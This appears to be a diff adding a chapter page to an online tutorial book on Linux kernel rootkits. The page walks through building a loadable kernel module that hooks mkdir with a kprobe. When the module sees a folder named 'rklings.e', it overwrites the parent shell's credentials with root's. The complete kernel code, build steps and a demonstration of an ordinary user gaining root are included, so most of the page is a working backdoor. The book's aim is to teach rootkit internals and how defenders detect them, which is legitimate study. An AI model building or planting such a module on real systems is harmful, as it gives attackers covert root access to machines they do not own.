@@ -1,0 +1,243 @@
+---
+title: Giving yourself root
+description: Turn the watching hook into a real rootkit, a folder name that hands you a root shell.
+---
+
+import Next from '../../../../components/Next.astro';
+import Opener from '../../../../components/Opener.astro';
+
+We'll now turn the hook from the last page into a rootkit. When a program creates a folder named `rklings.e`, it gives root to the shell that asked for it.
+
+<Opener of="giving-yourself-root" />
+
+This is the command from the [introduction](/introduction/), and here we build the simplest version of it. You don't have to understand every line yet, because Part II explains them one at a time.
+
+## Starting from the hook
+
+Copy the watching module to a new folder, and rename its source file. From here to the end of the book, the module is called `rklings`.
+
+```console
+# cd /root/code
+# cp -r watch rklings
+# cd rklings
+# mv watch.c rklings.c
+```
+
+Change the one line in the `Makefile` that names the module:
+
+```make title="Makefile" del={1} ins={2}
+obj-m += watch.o
+obj-m += rklings.o
+```
+
+## What makes a process root
+
+The kernel keeps a record of each process in its own memory: its PID, its name, the process that started it, and the user that it belongs to. In the code of the kernel, this record is a structure named `task_struct`. It points to a second one, `cred`, short for *credentials*, which says who the user is and what the process may do.
+
+You're already root in the virtual machine, so create an ordinary user to compare with. Her name is `alice`, and she gets `bash` as her shell, so that it behaves like the one you're used to:
+
+```console
+# useradd -m -s /bin/bash alice
+# id alice
+uid=1001(alice) gid=1001(alice) groups=1001(alice)
+```
+
+`bpftrace` can read these records. This program prints the user number from the record of each `mkdir`. Start it, wait for `Attached 1 probe`, and create one folder as root and one as `alice`:
+
+```console
+# bpftrace -e '
+kprobe:__x64_sys_mkdir /comm == "mkdir"/ {
+    $task = (struct task_struct *)curtask;
+    printf("%s is user %d\n", $task->comm, $task->cred->uid.val);
+}' &
+Attached 1 probe
+# mkdir /tmp/first
+mkdir is user 0
+# su alice -c 'mkdir /tmp/second'
+mkdir is user 1001
+# kill %%
+# rmdir /tmp/first /tmp/second
+```
+
+User 0 is root. When a process wants to open a file or load a module, the kernel looks at this record to decide whether it may. `alice` can't change hers, because it's in the kernel's memory. Our module is in the kernel too, so it can.
+
+## The code that gives root
+
+Changing the record takes about thirty lines of kernel code. Save them next to `rklings.c` as `creds.h`. The file contains one function, `rk_escalate_pid`, which makes the process with a given PID root.
+
+:::note[Only three lines matter]
+The function is about thirty lines, but only three do the real work. The rest checks for errors and counts who still uses each structure, so the kernel knows when to free it. Skim it for now.
+:::
+
+```c title="creds.h"
+#ifndef CREDS_H
+#define CREDS_H
+
+#include <linux/cred.h>
+#include <linux/pid.h>
+#include <linux/rcupdate.h>
+#include <linux/sched/task.h>
+
+static int rk_escalate_pid(pid_t pid)
+{
+	struct task_struct *task;
+	struct cred *new_cred;
+	const struct cred *old_cred, *old_real_cred;
+
+	rcu_read_lock();
+	task = pid_task(find_vpid(pid), PIDTYPE_PID);
+	if (!task) {
+		rcu_read_unlock();
+		return -ESRCH;
+	}
+	get_task_struct(task);
+	rcu_read_unlock();
+	if (!task->mm) {
+		put_task_struct(task);
+		return -EINVAL;
+	}
+
+	new_cred = prepare_kernel_cred(&init_task);
+	if (!new_cred) {
+		put_task_struct(task);
+		return -ENOMEM;
+	}
+
+	task_lock(task);
+	old_cred = task->cred;
+	old_real_cred = task->real_cred;
+	get_cred(new_cred);
+	rcu_assign_pointer(task->real_cred, new_cred);
+	rcu_assign_pointer(task->cred, new_cred);
+	task_unlock(task);
+
+	put_cred(old_cred);
+	put_cred(old_real_cred);
+	put_task_struct(task);
+	return 0;
+}
+
+#endif
+```
+
+Those three lines are:
+
+1. `pid_task` finds the record of the process.
+2. `prepare_kernel_cred` creates new credentials, as a copy of those of `init_task`, the kernel's own first task. They belong to root.
+3. The two lines with `rcu_assign_pointer` put the new credentials into the record. It has two pointers to them, `cred` and `real_cred`, and we change both.
+
+This code takes two shortcuts. In Linux, a process may only change its own credentials, but we change those of another one. If the shell used its old credentials at that very moment, they could be freed too early. It works because the shell is asleep, waiting for `mkdir` to finish.
+
+The second shortcut is about memory. `prepare_kernel_cred` asks the kernel for a small piece of memory. If none is free, the request waits, and the kernel gives the processor to another program in the meantime. That switch is forbidden while our handler runs, so a hook must never wait. If it did, the kernel would report a bug, and the computer could freeze. It works because the memory is almost always ready at once, but a careful rootkit wouldn't ask for it inside the hook. Part II comes back to both.
+
+## The handler
+
+Now replace the contents of `rklings.c`. The probe is the same as before, and the handler is new:
+
+```c title="rklings.c"
+#include <linux/module.h>
+#include <linux/kprobes.h>
+#include <linux/sched.h>
+#include <linux/uaccess.h>
+#include <asm/ptrace.h>
+#include "creds.h"
+
+static int on_mkdir(struct kprobe *probe, struct pt_regs *regs)
+{
+	struct pt_regs *args = (struct pt_regs *)regs_get_kernel_argument(regs, 0);
+	char name[128];
+
+	if (strncpy_from_user(name, (const char __user *)args->di, sizeof(name)) <= 0)
+		return 0;
+	if (strcmp(name, "rklings.e") == 0)
+		rk_escalate_pid(task_ppid_nr(current));
+	return 0;
+}
+
+static struct kprobe probe = {
+	.symbol_name = "__x64_sys_mkdir",
+	.pre_handler = on_mkdir,
+};
+
+static int rk_init(void) { return register_kprobe(&probe); }
+static void rk_exit(void) { unregister_kprobe(&probe); }
+module_init(rk_init);
+module_exit(rk_exit);
+
+MODULE_LICENSE("GPL");
+MODULE_DESCRIPTION("Gives root to whoever creates a folder named rklings.e");
+```
+
+The handler runs once for every `mkdir`, and only one name leads to root:
+
+<Opener of="the-handler" />
+
+`args` points to the registers that the program filled in, and the register `di`, which is `rdi` from Chapter 1, holds the address of the folder's name. The name itself is in the program's memory, so the handler copies it before it compares it.
+
+The process that becomes root is the shell. `current` is the `mkdir` program, which ends as soon as the folder is made, so making it root would be of no use. `task_ppid_nr(current)` is the PID of its *parent*, the process that started it, and `mkdir` was started by the shell.
+
+## A root shell from a folder
+
+From this page on, **Your code** next to the text has the complete files, as they should be at the end of the page. If something doesn't build, compare yours with them.
+
+Build the module and load it:
+
+```console
+# cd /root/code/rklings
+# make
+# insmod ./rklings.ko
+```
+
+Become `alice` with `su`, then create a folder named `rklings.e` and ask who you are:
+
+```console
+# su alice
+alice$ cd /tmp
+alice$ mkdir rklings.e
+alice$ id
+uid=0(root) gid=0(root) groups=0(root)
+alice$ exit
+```
+
+This shell is root, because its record now has the credentials of user 0. The account of `alice` hasn't changed, so a new shell of hers would be an ordinary one. She ran `mkdir` and then `id` in her own shell, and by the second command that shell belonged to root. Leaving the shell with `exit` returns to the root prompt.
+
+The handler compares the whole name, so `mkdir /tmp/rklings.e` wouldn't work. With any other name, `alice` stays an ordinary user:
+
+```console
+# su alice
+alice$ cd /tmp
+alice$ mkdir report
+alice$ id
+uid=1001(alice) gid=1001(alice) groups=1001(alice)
+alice$ exit
+```
+
+This is the idea from [What is a rootkit?](/foundations/meet-the-kernel/what-is-a-rootkit/). The hook asks *is it ours?*, and when the answer is yes, it changes what happens.
+
+## What is still missing
+
+The rootkit works, but it has three problems:
+
+- It leaves the folder behind. `rklings.e` is still in `/tmp`, and shows that someone used the rootkit:
+
+  ```console
+  # ls -ld /tmp/rklings.e
+  drwxrwxr-x 2 alice alice 40 Dec 26 22:14 /tmp/rklings.e
+  ```
+
+  Part II of the book stops the folder from being created.
+- It can't be turned off while it's loaded, and it gives root to anyone who knows the name. [Chapter 3](/foundations/state-and-ownership/) adds a setting that controls it.
+- It's easy to find, as the next page shows.
+
+Clean up before you go on:
+
+```console
+# rm -rf /tmp/rklings.e /tmp/report
+# rmmod rklings
+```
+
+<Next question="How would a defender find this rootkit?" href="/foundations/first-kernel-module/what-it-leaves-behind/" page="2.7 Catching it">
+
+The rootkit gives out root, and it leaves a folder behind every time. But a user can delete that folder, so a defender needs other traces.
+
+</Next>
